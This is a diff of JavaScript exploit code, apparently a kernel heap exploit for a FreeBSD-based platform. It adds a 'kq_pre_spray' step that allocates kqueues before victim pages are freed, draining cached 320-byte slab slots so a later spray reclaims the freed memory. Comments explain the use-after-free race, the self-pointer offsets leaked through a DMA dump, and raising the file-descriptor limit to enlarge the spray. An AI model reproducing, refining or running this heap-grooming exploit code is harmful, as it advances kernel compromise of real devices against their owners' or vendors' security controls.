@@ -2722,7 +2722,11 @@ var AGGR_PROBES_GPU = {
     // bin we want to reclaim for the kqueue task race. A reclaimed kqueue
     // contains self-pointers at +0x88 (kl_lockarg) and +0xe8 (ta_context), so
     // the DMA dump identifies its own heap address. syscall 362.
+    // kq_pre_spray allocates kqueues BEFORE the victim pages are freed: it
+    // consumes the 320-bin's cached free slots so the post-free spray must
+    // pull fresh slab pages (hopefully ours).
     var kqSpray = (s.kq_spray !== undefined) ? s.kq_spray : 0;
+    var kqPreSpray = (s.kq_pre_spray !== undefined) ? s.kq_pre_spray : 0;
     var MARKBUF = A.malloc(0x1000);
     for (var mz = 0; mz < 0x1000; mz += 8) A.write64(MARKBUF + mz, 0x4d4d4d4d4d4d4d4dn);
     var PIPEARR = A.malloc(Math.max(8, pipeSpray * 8)); A.zero(PIPEARR, Math.max(8, pipeSpray * 8));
@@ -2855,6 +2859,9 @@ var AGGR_PROBES_GPU = {
     var blkKqSpray = function () {
       for (var qk = 0; qk < kqSpray; qk++) pushC(A.syscall(S_kqueue, []));
     };
+    var blkKqPreSpray = function () {
+      for (var qp = 0; qp < kqPreSpray; qp++) pushC(A.syscall(S_kqueue, []));
+    };
     // Raise RLIMIT_NOFILE (FreeBSD: resource 8) if the sandbox allows it, so
     // the kqueue spray is not capped by the default fd limit.
     var RLIM = A.malloc(16); A.zero(RLIM, 16);
@@ -2926,8 +2933,9 @@ var AGGR_PROBES_GPU = {
       blkDst();
       blkSubmit();                                             // warm-up DMA P->DST
       blkWire();
+      blkPipe();                                               // control pipe keeps its fds
+      blkKqPreSpray();                                         // drain cached 320-bin slots
       blkFree();
-      blkPipe();
       blkKqSpray();
       blkPipeSpray();
       if (s.refresh_check !== false) {
